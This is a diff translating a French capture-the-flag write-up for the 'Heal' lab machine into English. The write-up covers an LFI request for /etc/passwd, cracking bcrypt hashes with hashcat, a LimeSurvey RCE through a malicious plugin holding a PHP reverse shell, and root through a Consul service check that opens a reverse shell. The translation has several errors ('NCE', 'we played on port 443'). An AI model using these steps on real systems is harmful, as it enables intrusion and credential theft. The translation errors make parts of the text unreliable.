@@ -34,23 +34,23 @@ layout:
 * Privilege Escalation via Consul
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (544).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (545).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.46 -oG allPorts
@@ -58,9 +58,9 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.46 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (546).png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap: (22,80)
+Port Version Scan with Nmap: (22,80)
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.46 -oN targeted
@@ -68,7 +68,7 @@ nmap -sCV -p22,80 10.10.11.46 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (547).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/{0FF45857-4D47-4BA8-A332-DBDCC2FDC645}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -76,11 +76,11 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 <figure><img src="../../../.gitbook/assets/{2F7D737A-6C23-41C6-A261-A4FBB8987C21}.png" alt=""><figcaption></figcaption></figure>
 
-Sur le site principal, on trouve la possibilité de **créer un compte utilisateur**.
+On the main site, we find the possibility to **create a user account**.
 
 <figure><img src="../../../.gitbook/assets/image (548).png" alt=""><figcaption></figcaption></figure>
 
-Une fois connecté, on découvre une fonctionnalité permettant **d’exporter un CV au format PDF**.
+Once connected, one discovers a feature that allows **to export a CV in PDF format**.
 
 <figure><img src="../../../.gitbook/assets/image (555).png" alt=""><figcaption></figcaption></figure>
 
@@ -90,7 +90,7 @@ Une fois connecté, on découvre une fonctionnalité permettant **d’exporter u
 
 #### Exploitation LFI via `resume`
 
-En interceptant la requête liée au téléchargement de CV, on découvre une vulnérabilité LFI:
+By intercepting the CV download request, we discover a LFI vulnerability:
 
 ```json
 GET /download?filename=../../../../../etc/passwd HTTP/1.1
@@ -98,19 +98,19 @@ Host: heal.htb
 Authorization: Bearer <token>
 ```
 
-> ⚠️ Il est **obligatoire d’inclure le token d’authentification**, sinon la requête échoue.
+> It is **mandatory to include token authentication**, otherwise the query fails.
 
 <figure><img src="../../../.gitbook/assets/{BB2FC273-46B8-4371-83FD-0ED35536EBE8}.png" alt=""><figcaption></figcaption></figure>
 
 ### Extraction de fichiers sensibles
 
-#### Accès à la base de données SQLite
+#### Access to SQLite database
 
-En énumérant les fichiers sensibles, on découvre une redirection vers `/storage/development.sqlite3`
+By listing sensitive files, we discover a redirect to `/storage/development.sqlite3`
 
 <figure><img src="../../../.gitbook/assets/image (557).png" alt=""><figcaption></figcaption></figure>
 
-On télécharge la base de données et on extrait deux comptes avec leurs **hashs bcrypt** :
+The database is downloaded and two accounts are extracted with their **hashes bcrypt**:
 
 ```
 admin@heal.htb
@@ -124,7 +124,7 @@ $2a$12$dUZ/O7KJT3.zE4TOK8p4RuxH3t.Bz45DSr7A94VLvY9SWx1GCSZnG
 
 ### Crack des hashs
 
-#### Utilisation de Hashcat
+#### Using Hashcat
 
 On utilise **Hashcat** pour tenter de cracker les hashs via `rockyou.txt` :
 
@@ -132,18 +132,18 @@ On utilise **Hashcat** pour tenter de cracker les hashs via `rockyou.txt` :
 hashcat -m 3200 hash /usr/share/wordlists/rockyou.txt
 ```
 
-> Résultat : on trouve le mot de passe de **ralph**\
+> Result: we find the password for **ralph**\
 > `ralph@heal.htb : 147258369`
 
 <figure><img src="../../../.gitbook/assets/image (559).png" alt=""><figcaption></figcaption></figure>
 
-### Découverte de sous-domaine : `take-survey`
+### Discovery of subdomain: `take-survey`
 
 <figure><img src="../../../.gitbook/assets/image (554).png" alt=""><figcaption></figcaption></figure>
 
 #### Ajout dans `/etc/hosts`
 
-Un nouveau sous-domaine apparaît dans l’application. On l’ajoute à notre fichier hosts
+A new sub-domain appears in the application. We add it to our host files
 
 ## Vulnerability LimeSurvey CMS
 
@@ -151,20 +151,20 @@ Un nouveau sous-domaine apparaît dans l’application. On l’ajoute à notre f
 
 <figure><img src="../../../.gitbook/assets/{C71FDCBF-5AD2-48E4-84D2-95FB8C960697}.png" alt=""><figcaption></figcaption></figure>
 
-#### Accès à l’espace admin
+#### Access to admin space
 
-On découvre que l’interface d’administration est accessible à l’URL suivante:
+It is discovered that the administration interface is accessible to the following URL:
 
 `http://take-survey.heal.htb/index.php/admin`
 
-On se connecte avec les identifiants de Ralph :
+We connect to Ralph's IDs:
 
 * **Username** : `ralph`
 * **Password** : `147258369`
 
 <figure><img src="../../../.gitbook/assets/image (560).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons repéré que la version utilisée de LimeSurvey était **6.6.4**, qui est vulnérable à une **Remote Code Execution (RCE)**.
+We found that the version used of LimeSurvey was **6.6.4**, which is vulnerable to a **Remote Code Execution (NCE)**.
 
 <figure><img src="../../../.gitbook/assets/image (2957).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -172,11 +172,11 @@ Nous avons repéré que la version utilisée de LimeSurvey était **6.6.4**, qui
 
 {% embed url="https://github.com/N4s1rl1/Limesurvey-6.6.4-RCE" %}
 
-Nous avons adapté le script d’exploitation à notre situation.
+We adapted the operating script to our situation.
 
 <figure><img src="../../../.gitbook/assets/image (2958).png" alt=""><figcaption></figcaption></figure>
 
-Tout d'abord, nous avons créé un fichier compressé contenant un fichier `config.xml` et un script PHP de reverse shell :
+First, we created a compressed file containing a `config.xml` file and a PHP shell reverse script:
 
 ```bash
 zip -r N4s1rl1.zip config.xml revshell.php
@@ -184,25 +184,25 @@ zip -r N4s1rl1.zip config.xml revshell.php
 
 <figure><img src="../../../.gitbook/assets/image (2959).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, nous avons installé ce plugin malveillant via l'interface web de LimeSurvey.
+Then we installed this malicious plugin via the LimeSurvey web interface.
 
 <figure><img src="../../../.gitbook/assets/image (2960).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (2961).png" alt="" width="501"><figcaption></figcaption></figure>
 
-En passant la souris sur le plugin installé, nous avons détecté l'ID du plugin.
+By passing the mouse on the installed plugin, we detected the plugin ID.
 
 <figure><img src="../../../.gitbook/assets/image (2962).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (2963).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Après avoir modifié le script pour inclure cet ID, nous avons mis notre écoute sur le port 443 :
+After editing the script to include this ID, we played on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-Enfin, nous avons exécuté l'exploit via Python :
+Finally, we executed the exploit via Python:
 
 ```bash
 python3 exploit.py http://take-survey.heal.htb ralph 147258369 80
@@ -225,18 +225,18 @@ stty rows 44 columns 184
 
 ## Pivoting User ron
 
-En explorant la machine, nous avons trouvé un autre utilisateur **ron**.
+By exploring the machine, we found another user **ron**.
 
 <figure><img src="../../../.gitbook/assets/{2F7E298B-6E90-4994-9452-18D007F91EAE}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Un fichier de configuration dans le dossier `application` contenait des identifiants et mots de passe pour l'accès à la base de données :
+A configuration file in the `application` folder contained logins and passwords for database access:
 
 * username = `db_user`
 * password = `AdmiDi0_pA$$w0rd`
 
 <figure><img src="../../../.gitbook/assets/image (2967).png" alt=""><figcaption></figcaption></figure>
 
-Avec ces identifiants, nous avons pu accéder au compte de **ron**, ce qui nous a permis d’obtenir le **flag user.txt**.
+With these credentials, we were able to access the account of **ron**, which enabled us to obtain the **flag user.txt**.
 
 <figure><img src="../../../.gitbook/assets/{4EC0BEF1-07E3-46DD-B5FF-1BA92594D0E5}.png" alt=""><figcaption></figcaption></figure>
 
@@ -246,13 +246,13 @@ Avec ces identifiants, nous avons pu accéder au compte de **ron**, ce qui nous 
 
 ## **Privilege Escalation**
 
-### Découverte du Port 8500 (Consul)
+### Discovery of Port 8500 (Consul)
 
-En observant les ports ouverts, nous avons repéré le port **8500**, qui correspond à l'interface web de Consul.
+Looking at the open ports, we found the port **8500**, which corresponds to the web interface of Consul.
 
 <figure><img src="../../../.gitbook/assets/image (2973).png" alt=""><figcaption></figcaption></figure>
 
-Après avoir effectué une requête sur `127.0.0.1:8500/ui/`, nous avons trouvé la version de Consul **1.19.2**.
+After making a query on `127.0.0.1:8500/ui/`, we found the version of Consul **1.19.2**.
 
 ```bash
 curl 127.0.0.1:8500/ui/
@@ -260,19 +260,19 @@ curl 127.0.0.1:8500/ui/
 
 <figure><img src="../../../.gitbook/assets/image (2974).png" alt=""><figcaption></figcaption></figure>
 
-#### Vérification de l'Accès à l'API REST
+#### REST API Access Check
 
-Nous avons testé l'API REST de Consul pour vérifier si elle était accessible sans authentification :
+We tested the Consul REST API to check if it was accessible without authentication:
 
 ```bash
 curl http://127.0.0.1:8500/v1/agent/self
 ```
 
-Nous avons obtenu une réponse confirmant que l'API était ouverte.
+We obtained an answer confirming that the API was open.
 
 ### Exploitation via une Check Malveillante
 
-Nous avons enregistré un service avec une check malveillante en utilisant une commande bash pour ouvrir un reverse shell vers notre machine :
+We recorded a service with a malicious check using a bash command to open a shell reverse to our machine:
 
 ```bash
 nc -lvnp 4444
@@ -280,7 +280,7 @@ nc -lvnp 4444
 
 #### Enregistrement d’un service avec une check malveillante
 
-Consul permet d’enregistrer dynamiquement des services via une requête HTTP. On exploite cela pour créer une "check" qui exécute une commande bash.
+Consul allows dynamic recording of services via an HTTP request. We use this to create a "check" that executes a bash command.
 
 ```bash
 curl -X PUT http://127.0.0.1:8500/v1/agent/service/register -d '{
@@ -295,10 +295,10 @@ curl -X PUT http://127.0.0.1:8500/v1/agent/service/register -d '{
 
 Ce que fait ce payload :
 
-* `Check.Args[]` : contient une commande bash qui ouvre un **reverse shell**.
-* `Interval`: définit une exécution automatique toutes les 10 secondes.
+* `Check.Args[]`: contains a bash command that opens a **reverse shell**.
+* `Interval`: Sets automatic execution every 10 seconds.
 
-En exécutant ce payload, nous avons réussi à obtenir un shell root.
+By running this payload, we managed to get a root shell.
 
 <figure><img src="../../../.gitbook/assets/{ECA0A6E5-FC3C-4FE7-BFB8-AF9E5F0EEC6F}.png" alt=""><figcaption></figcaption></figure>
 
